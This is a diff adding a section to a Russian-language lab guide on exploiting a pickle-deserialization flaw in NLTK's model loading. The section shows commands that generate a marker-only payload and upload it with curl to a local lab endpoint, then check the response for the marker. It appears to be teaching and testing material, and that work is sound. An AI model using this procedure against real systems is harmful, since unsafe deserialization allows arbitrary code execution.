@@ -124,6 +124,20 @@ curl -sS http://127.0.0.1:8001/ | grep -Ein '<form|type=.file|enctype=.multipart
 ## 4. Blackbox-гипотеза
 
 Если маркер появляется после вызова `TransitionParser.parse()` с загруженным файлом, подтверждено выполнение pickle gadget во время десериализации. Сам факт приёма файла или HTTP 200 не доказывает эксплуатацию.
+### 3.4 Эксплуатация уязвимости в Blackbox
+
+Создайте учебный pickle только штатным генератором репозитория и загрузите его в локальный LAB endpoint. Payload выводит фиксированный маркер и не выполняет произвольных действий.
+
+```bash
+python3 tools/generate_nltk_cve_payload.py /tmp/lab06-exploit.pkl
+curl -sS -D lab06-exploit.headers -o lab06-exploit.json -b reader.cookies -F 'model=@/tmp/lab06-exploit.pkl;filename=lab06-exploit.pkl;type=application/octet-stream' http://127.0.0.1:8001/_lab/cve/nltk-model/
+head -n 1 lab06-exploit.headers
+grep -F 'NLTK-CVE-78683-OK' lab06-exploit.json
+rm -f /tmp/lab06-exploit.pkl
+```
+
+Маркер подтверждает прохождение pickle через уязвимый NLTK model-loading path. Используйте только созданный генератором файл; не загружайте чужие pickle-модели.
+
 
 ## 5. Whitebox — первопричина
 
